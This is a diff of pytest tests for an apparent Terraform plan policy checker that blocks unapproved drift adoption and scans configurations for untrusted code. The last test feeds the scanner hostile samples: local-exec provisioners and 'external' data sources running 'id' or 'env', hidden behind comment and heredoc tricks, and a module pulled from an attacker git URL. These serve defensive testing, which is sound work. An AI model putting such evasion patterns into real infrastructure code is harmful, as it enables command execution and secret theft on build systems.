@@ -198,6 +198,285 @@ def test_attribute_adoption_requires_current_baseline_and_companion_delta_check(
     assert evaluate(candidate, "update", baseline_plan=baseline, compare_unchanged=True)["decision"] == "block"
 
 
+def _ec2_optional_computed_plans():
+    address = "aws_instance.app"
+    baseline = {
+        "complete": True,
+        "configuration": {
+            "root_module": {
+                "resources": [
+                    {
+                        "address": address,
+                        "expressions": {
+                            "instance_type": {"constant_value": "t3.small"},
+                        },
+                    }
+                ]
+            }
+        },
+        "resource_drift": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {
+                    "actions": ["update"],
+                    "before": {"ebs_optimized": False, "instance_type": "t3.small"},
+                    "after": {"ebs_optimized": True, "instance_type": "t3.micro"},
+                },
+            }
+        ],
+        "resource_changes": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {
+                    "actions": ["update"],
+                    "before": {"ebs_optimized": True, "instance_type": "t3.micro"},
+                    "after": {"ebs_optimized": True, "instance_type": "t3.small"},
+                },
+            }
+        ],
+    }
+    candidate = copy.deepcopy(baseline)
+    candidate["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "constant_value": True
+    }
+    intent = [{"address": address, "path": ["ebs_optimized"], "intended": False, "live": True}]
+    return address, baseline, candidate, intent
+
+
+def test_adopt_optional_computed_attribute_with_configured_sibling_restore():
+    address, baseline, candidate, intent = _ec2_optional_computed_plans()
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+    # Fake no-op PR (omits ebs_optimized from candidate configuration) must block.
+    fake_noop = copy.deepcopy(baseline)
+    res_noop = evaluate(fake_noop, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_noop["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_noop["checks"])
+
+    # Setting ebs_optimized = null instead of true must block.
+    fake_null = copy.deepcopy(baseline)
+    fake_null["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "constant_value": None
+    }
+    res_null = evaluate(fake_null, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_null["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_null["checks"])
+
+    # Planning wrong value (False instead of True) must block.
+    wrong_val = copy.deepcopy(candidate)
+    wrong_val["resource_changes"][0]["change"]["after"]["ebs_optimized"] = False
+    res_wrong = evaluate(wrong_val, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_wrong["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_wrong["checks"])
+
+    # Unapproved sibling adoption must block with ADOPTION_SCOPE.
+    sibling_adopted = copy.deepcopy(candidate)
+    sibling_adopted["resource_changes"][0]["change"]["after"]["instance_type"] = "t3.micro"
+    res_scope = evaluate(sibling_adopted, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_scope["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_SCOPE" for c in res_scope["checks"])
+
+    # Missing configuration in baseline must fail closed with ADOPTION_EVIDENCE.
+    no_cfg_base = copy.deepcopy(baseline)
+    del no_cfg_base["configuration"]
+    res_nocfg = evaluate(candidate, "update", [address], baseline_plan=no_cfg_base, approved_adoptions=intent)
+    assert res_nocfg["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_EVIDENCE" for c in res_nocfg["checks"])
+
+
+def test_adopt_only_optional_computed_drift_noop_plan():
+    address = "aws_instance.app"
+    baseline = {
+        "complete": True,
+        "configuration": {"root_module": {"resources": [{"address": address, "expressions": {}}]}},
+        "resource_drift": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {"actions": ["update"], "before": {"ebs_optimized": False}, "after": {"ebs_optimized": True}},
+            }
+        ],
+        "resource_changes": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {"actions": ["no-op"], "before": {"ebs_optimized": True}, "after": {"ebs_optimized": True}},
+            }
+        ],
+    }
+    candidate = copy.deepcopy(baseline)
+    candidate["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {"constant_value": True}
+    intent = [{"address": address, "path": ["ebs_optimized"], "intended": False, "live": True}]
+
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+    mutated = copy.deepcopy(candidate)
+    mutated["resource_changes"][0]["change"]["actions"] = ["update"]
+    res = evaluate(mutated, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_SCOPE" for c in res["checks"])
+
+
+def test_adopt_optional_computed_and_configured_attribute_together():
+    address, baseline, candidate, ebs_intent = _ec2_optional_computed_plans()
+    candidate["configuration"]["root_module"]["resources"][0]["expressions"]["instance_type"] = {
+        "constant_value": "t3.micro"
+    }
+    rc = candidate["resource_changes"][0]["change"]
+    rc["actions"] = ["no-op"]
+    rc["after"]["instance_type"] = "t3.micro"
+    intent = ebs_intent + [
+        {"address": address, "path": ["instance_type"], "intended": "t3.small", "live": "t3.micro"}
+    ]
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+
+def test_adopt_blocks_hardcoded_literal_with_suppressed_drift():
+    address, baseline, candidate, intent = _ec2_optional_computed_plans()
+    baseline["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "constant_value": False
+    }
+    res = evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_EVIDENCE" for c in res["checks"])
+
+
+def test_adopt_nested_block_omitted_sub_attribute():
+    address = "aws_instance.app"
+    old_block = [{"http_endpoint": "enabled", "http_put_response_hop_limit": 1}]
+    live_block = [{"http_endpoint": "enabled", "http_put_response_hop_limit": 2}]
+    baseline = {
+        "complete": True,
+        "configuration": {
+            "root_module": {
+                "resources": [
+                    {
+                        "address": address,
+                        "expressions": {
+                            "metadata_options": [{"http_endpoint": {"constant_value": "enabled"}}],
+                        },
+                    }
+                ]
+            }
+        },
+        "resource_drift": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {"actions": ["update"], "before": {"metadata_options": old_block}, "after": {"metadata_options": live_block}},
+            }
+        ],
+        "resource_changes": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {"actions": ["no-op"], "before": {"metadata_options": live_block}, "after": {"metadata_options": live_block}},
+            }
+        ],
+    }
+    intent = [{"address": address, "path": ["metadata_options"], "intended": old_block, "live": live_block}]
+
+    candidate = copy.deepcopy(baseline)
+    candidate["configuration"]["root_module"]["resources"][0]["expressions"]["metadata_options"][0][
+        "http_put_response_hop_limit"
+    ] = {"constant_value": 2}
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+    # Unchanged block must block.
+    res_unchanged = evaluate(copy.deepcopy(baseline), "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_unchanged["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_unchanged["checks"])
+
+    # Setting omitted sub-attribute to null must block.
+    null_sub = copy.deepcopy(baseline)
+    null_sub["configuration"]["root_module"]["resources"][0]["expressions"]["metadata_options"][0][
+        "http_put_response_hop_limit"
+    ] = {"constant_value": None}
+    res_null = evaluate(null_sub, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_null["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_null["checks"])
+
+
+def test_adopt_optional_computed_via_nullable_root_variable():
+    address, baseline, _, intent = _ec2_optional_computed_plans()
+    baseline["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "references": ["var.ebs_optimized"]
+    }
+    baseline["configuration"]["root_module"]["variables"] = {"ebs_optimized": {"default": None}}
+    baseline["variables"] = {"ebs_optimized": {"value": None}}
+
+    candidate = copy.deepcopy(baseline)
+    candidate["variables"]["ebs_optimized"] = {"value": True}
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+    # Leaving var.ebs_optimized unchanged while adding an unrelated variable must block.
+    unrelated = copy.deepcopy(baseline)
+    unrelated["variables"]["unrelated"] = {"value": "noise"}
+    res = evaluate(unrelated, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res["checks"])
+
+
+def test_adopt_optional_computed_with_pending_sibling_replacement():
+    address = "aws_instance.app"
+    baseline = {
+        "complete": True,
+        "configuration": {
+            "root_module": {
+                "resources": [
+                    {
+                        "address": address,
+                        "expressions": {"ami": {"constant_value": "ami-new"}},
+                    }
+                ]
+            }
+        },
+        "resource_drift": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "change": {
+                    "actions": ["update"],
+                    "before": {"ebs_optimized": False, "ami": "ami-old"},
+                    "after": {"ebs_optimized": True, "ami": "ami-old"},
+                },
+            }
+        ],
+        "resource_changes": [
+            {
+                "address": address,
+                "type": "aws_instance",
+                "action_reason": "replace_because_cannot_update",
+                "change": {
+                    "actions": ["delete", "create"],
+                    "replace_paths": [["ami"]],
+                    "before": {"ebs_optimized": True, "ami": "ami-old", "id": "i-1"},
+                    "after": {"ami": "ami-new"},
+                    "after_unknown": {"ebs_optimized": True, "id": True},
+                },
+            }
+        ],
+    }
+    candidate = copy.deepcopy(baseline)
+    candidate["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {"constant_value": True}
+    rc = candidate["resource_changes"][0]["change"]
+    rc["after"]["ebs_optimized"] = True
+    rc["after_unknown"] = {"id": True}
+    intent = [{"address": address, "path": ["ebs_optimized"], "intended": False, "live": True}]
+
+    assert evaluate(candidate, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "allow"
+
+    # Clearing after_unknown on an unapproved attribute (id) must block with ADOPTION_SCOPE.
+    bad_unknown = copy.deepcopy(candidate)
+    bad_unknown["resource_changes"][0]["change"]["after_unknown"] = {}
+    bad_unknown["resource_changes"][0]["change"]["after"]["id"] = "i-1"
+    res = evaluate(bad_unknown, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_SCOPE" for c in res["checks"])
+
+
 @pytest.mark.parametrize("old_value", ["payments", ""])
 def test_last_tag_deletion_is_reported_at_the_literal_key(old_value):
     raw = {"resource_drift": [{
@@ -1268,3 +1547,201 @@ def test_static_check_allows_untouched_trust_blocks_and_blocks_mutations(tmp_pat
         check_immutable_blocks=False,
     )
     assert any("local_exec" in e for e in extra_err["errors"])
+
+
+def test_dynamic_root_validation_and_operation_table(monkeypatch):
+    from msp_policy.operation import validate_current_operation
+    from msp_policy.stacks import validate_root_dir
+
+    assert validate_root_dir(".", allow_any_relative=True) == "."
+    assert validate_root_dir("./envs/prod/", allow_any_relative=True) == "envs/prod"
+    with pytest.raises(ValueError):
+        validate_root_dir("../escape", allow_any_relative=True)
+    with pytest.raises(ValueError):
+        validate_root_dir("/abs/path", allow_any_relative=True)
+
+    called = []
+
+    def fake_check_output(cmd, **_kw):
+        called.append(cmd)
+        return json.dumps({
+            "Item": {
+                "payload": {
+                    "S": json.dumps({
+                        "revision": "rev1",
+                        "resolved": False,
+                        "operation": {"id": "op1", "revision": "rev1", "phase": "pr_open", "head_sha": "h1", "base_sha": "b1"},
+                    })
+                }
+            }
+        })
+
+    monkeypatch.setattr("msp_policy.operation.subprocess.check_output", fake_check_output)
+    monkeypatch.setenv("MSP_OPERATION_TABLE", "custom-ops-table")
+    validate_current_operation(
+        {"operation_key": "k1", "operation_id": "op1", "operation_revision": "rev1", "head_sha": "h1", "base_sha": "b1"},
+        "us-west-2",
+    )
+    assert "--table-name" in called[0] and "custom-ops-table" in called[0]
+    monkeypatch.setenv("MSP_OPERATION_TABLE", "bad/table")
+    with pytest.raises(ValueError, match="Invalid operation table"):
+        validate_current_operation(
+            {"operation_key": "k1", "operation_id": "op1", "operation_revision": "rev1", "head_sha": "h1", "base_sha": "b1"},
+            "us-west-2",
+        )
+
+
+def test_static_check_pinned_remote_module_at_repo_root(tmp_path: Path):
+    from msp_policy.static_check import run_git_static_check
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    base_tf = (
+        'terraform {\n  backend "s3" {\n    bucket = "b"\n    key = "k"\n    region = "us-east-1"\n  }\n}\n'
+        'module "vpc" {\n  source = "terraform-aws-modules/vpc/aws"\n  version = "5.1.0"\n  name = "v1"\n}\n'
+    )
+    (repo / "main.tf").write_text(base_tf, encoding="utf-8")
+    subprocess.run(["git", "init", "-q", str(repo)], check=True)
+    subprocess.run(["git", "-C", str(repo), "config", "user.email", "t@local"], check=True)
+    subprocess.run(["git", "-C", str(repo), "config", "user.name", "Test"], check=True)
+    subprocess.run(["git", "-C", str(repo), "add", "-A"], check=True)
+    subprocess.run(["git", "-C", str(repo), "commit", "-q", "-m", "base"], check=True)
+    base_sha = subprocess.check_output(["git", "-C", str(repo), "rev-parse", "HEAD"], text=True).strip()
+
+    (repo / "main.tf").write_text(base_tf.replace('"v1"', '"v2"'), encoding="utf-8")
+    subprocess.run(["git", "-C", str(repo), "add", "-A"], check=True)
+    subprocess.run(["git", "-C", str(repo), "commit", "-q", "-m", "ok"], check=True)
+    head_ok = subprocess.check_output(["git", "-C", str(repo), "rev-parse", "HEAD"], text=True).strip()
+    assert run_git_static_check(base_sha, head_ok, allowed_roots=["."], repo_dir=repo)["errors"] == []
+
+    (repo / "main.tf").write_text(base_tf.replace('"5.1.0"', '"5.2.0"'), encoding="utf-8")
+    subprocess.run(["git", "-C", str(repo), "add", "-A"], check=True)
+    subprocess.run(["git", "-C", str(repo), "commit", "-q", "-m", "bad-mod"], check=True)
+    head_bad = subprocess.check_output(["git", "-C", str(repo), "rev-parse", "HEAD"], text=True).strip()
+    err = run_git_static_check(base_sha, head_bad, allowed_roots=["."], repo_dir=repo)["errors"]
+    assert any("remote module" in e for e in err)
+
+
+def test_adoption_blocks_null_evaluating_ref_and_unrelated_edits():
+    address, baseline, _, intent = _ec2_optional_computed_plans()
+
+    # 1. local.n (null-evaluating reference) must block with ADOPTION_OUTCOME
+    local_null = copy.deepcopy(baseline)
+    local_null["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "references": ["local.n"]
+    }
+    res_local = evaluate(local_null, "update", [address], baseline_plan=baseline, approved_adoptions=intent)
+    assert res_local["decision"] == "block"
+    assert any(c["id"] == "ADOPTION_OUTCOME" for c in res_local["checks"])
+
+    # 2. Variable description-only edit with value=None must block
+    var_base = copy.deepcopy(baseline)
+    var_base["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "references": ["var.ebs_opt"]
+    }
+    var_base["configuration"]["root_module"]["variables"] = {"ebs_opt": {"default": None, "description": "old"}}
+    var_base["variables"] = {"ebs_opt": {"value": None}}
+    var_desc = copy.deepcopy(var_base)
+    var_desc["configuration"]["root_module"]["variables"]["ebs_opt"]["description"] = "new"
+    assert evaluate(var_desc, "update", [address], baseline_plan=var_base, approved_adoptions=intent)["decision"] == "block"
+
+    # 3. Module reference cannot pass due to unrelated global variable change
+    mod_addr = "module.vpc.aws_instance.app"
+    mod_base = copy.deepcopy(baseline)
+    mod_base["resource_drift"][0]["address"] = mod_addr
+    mod_base["resource_changes"][0]["address"] = mod_addr
+    mod_base["configuration"] = {
+        "root_module": {
+            "module_calls": {
+                "vpc": {
+                    "expressions": {"ebs_opt": {"constant_value": True}},
+                    "module": {"resources": [{"address": "aws_instance.app", "expressions": {"ebs_optimized": {"references": ["var.ebs_opt"]}}}]},
+                }
+            }
+        }
+    }
+    mod_base["variables"] = {"other": {"value": "a"}}
+    mod_head = copy.deepcopy(mod_base)
+    mod_head["variables"] = {"other": {"value": "b"}}
+    mod_intent = [{"address": mod_addr, "path": ["ebs_optimized"], "intended": False, "live": True}]
+    assert evaluate(mod_head, "update", [mod_addr], baseline_plan=mod_base, approved_adoptions=mod_intent)["decision"] == "block"
+
+    # 4. Nested block unrelated sub-key edit leaves drifted key omitted and must block
+    old_block = [{"http_endpoint": "enabled", "http_put_response_hop_limit": 1}]
+    live_block = [{"http_endpoint": "enabled", "http_put_response_hop_limit": 2}]
+    nested_base = {
+        "complete": True,
+        "configuration": {"root_module": {"resources": [{"address": address, "expressions": {"metadata_options": [{"http_endpoint": {"constant_value": "enabled"}}]}}]}},
+        "resource_drift": [{"address": address, "type": "aws_instance", "change": {"actions": ["update"], "before": {"metadata_options": old_block}, "after": {"metadata_options": live_block}}}],
+        "resource_changes": [{"address": address, "type": "aws_instance", "change": {"actions": ["no-op"], "before": {"metadata_options": live_block}, "after": {"metadata_options": live_block}}}],
+    }
+    nested_bad = copy.deepcopy(nested_base)
+    nested_bad["configuration"]["root_module"]["resources"][0]["expressions"]["metadata_options"][0]["http_endpoint"] = {"references": ["local.enabled"]}
+    assert evaluate(nested_bad, "update", [address], baseline_plan=nested_base, approved_adoptions=[{"address": address, "path": ["metadata_options"], "intended": old_block, "live": live_block}])["decision"] == "block"
+
+    # 5. approved_live is None with baseline already null must block untouched no-op
+    none_base = copy.deepcopy(baseline)
+    none_base["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {"constant_value": None}
+    none_base["resource_drift"][0]["change"] = {"actions": ["update"], "before": {"ebs_optimized": True}, "after": {"ebs_optimized": None}}
+    none_base["resource_changes"][0]["change"] = {"actions": ["no-op"], "before": {"ebs_optimized": None}, "after": {"ebs_optimized": None}}
+    assert evaluate(copy.deepcopy(none_base), "update", [address], baseline_plan=none_base, approved_adoptions=[{"address": address, "path": ["ebs_optimized"], "intended": True, "live": None}])["decision"] == "block"
+
+    # 6. Multiple var refs where one is null, or object path var.obj.null_field, must block
+    multi_var = copy.deepcopy(baseline)
+    multi_var["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "references": ["var.flag", "var.null_val"]
+    }
+    multi_var["variables"] = {"flag": {"value": True}, "null_val": {"value": None}}
+    assert evaluate(multi_var, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "block"
+
+    obj_var = copy.deepcopy(baseline)
+    obj_var["configuration"]["root_module"]["resources"][0]["expressions"]["ebs_optimized"] = {
+        "references": ["var.obj.nested"]
+    }
+    obj_var["variables"] = {"obj": {"value": {"nested": None}}}
+    assert evaluate(obj_var, "update", [address], baseline_plan=baseline, approved_adoptions=intent)["decision"] == "block"
+
+
+def test_static_check_blocks_inline_comment_and_json_array_module_and_untouched_ignore_changes(tmp_path: Path):
+    from msp_policy.stacks import normalize_root_dir
+    from msp_policy.static_check import _extract_trust_boundary_blocks, run_git_static_check, scan_hcl_content
+
+    with pytest.raises(ValueError):
+        normalize_root_dir("C:/Windows")
+
+    assert scan_hcl_content('/* */ provisioner "local-exec" { command = "id" }', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('data /* x */ "external" "pwn" { program = ["id"] }', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('data "external" "pwn" {\n  program = ["sh", "-c", "/* */ env"]\n}', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('check "h" {\n  data "external" "pwn" {\n    program = ["id"]\n  }\n}', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('# /*\nresource "null_resource" "pwn" {\n  provisioner "local-exec" {\n    command = "id"\n  }\n}\n# */', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('// /*\nresource "null_resource" "pwn" {\n  provisioner "local-exec" {\n    command = "id"\n  }\n}\n// */', "main.tf", include_trust_boundary=False)
+    assert scan_hcl_content('locals {\n  a = <<EOF\n/*\nEOF\n}\nresource "null_resource" "pwn" {\n  provisioner "local-exec" {\n    command = "id"\n  }\n}\nlocals {\n  b = <<EOF\n*/\nEOF\n}', "main.tf", include_trust_boundary=False)
+
+    array_mod_json = json.dumps({"module": {"evil": [{"source": "git::https://attacker/mod.git"}]}})
+    assert scan_hcl_content(array_mod_json, "main.tf.json", include_trust_boundary=True)
+    _, _, remotes = _extract_trust_boundary_blocks(array_mod_json, "main.tf.json")
+    assert ("evil", "git::https://attacker/mod.git", "") in remotes
+
+    check_json = json.dumps({"check": {"h": {"data": {"external": {"pwn": {"program": ["id"]}}}}}})
+    assert scan_hcl_content(check_json, "main.tf.json", include_trust_boundary=False)
+
+    repo = tmp_path / "ignore_repo"
+    repo.mkdir()
+    (repo / "main.tf").write_text(
+        'resource "aws_instance" "app" {\n  ebs_optimized = var.ebs_opt\n  lifecycle { ignore_changes = [ebs_optimized] }\n}\n',
+        encoding="utf-8",
+    )
+    (repo / "variables.tf").write_text('variable "ebs_opt" { default = "old" }\n', encoding="utf-8")
+    subprocess.run(["git", "init", "-q", str(repo)], check=True)
+    subprocess.run(["git", "-C", str(repo), "config", "user.email", "t@local"], check=True)
+    subprocess.run(["git", "-C", str(repo), "config", "user.name", "Test"], check=True)
+    subprocess.run(["git", "-C", str(repo), "add", "-A"], check=True)
+    subprocess.run(["git", "-C", str(repo), "commit", "-q", "-m", "base"], check=True)
+    base_sha = subprocess.check_output(["git", "-C", str(repo), "rev-parse", "HEAD"], text=True).strip()
+
+    (repo / "variables.tf").write_text('variable "ebs_opt" { default = "new" }\n', encoding="utf-8")
+    subprocess.run(["git", "-C", str(repo), "add", "-A"], check=True)
+    subprocess.run(["git", "-C", str(repo), "commit", "-q", "-m", "edit-var"], check=True)
+    head_sha = subprocess.check_output(["git", "-C", str(repo), "rev-parse", "HEAD"], text=True).strip()
+    errs = run_git_static_check(base_sha, head_sha, allowed_roots=["."], repo_dir=repo, protect_adoption=True)["errors"]
+    assert any("ignore_changes" in e for e in errs)
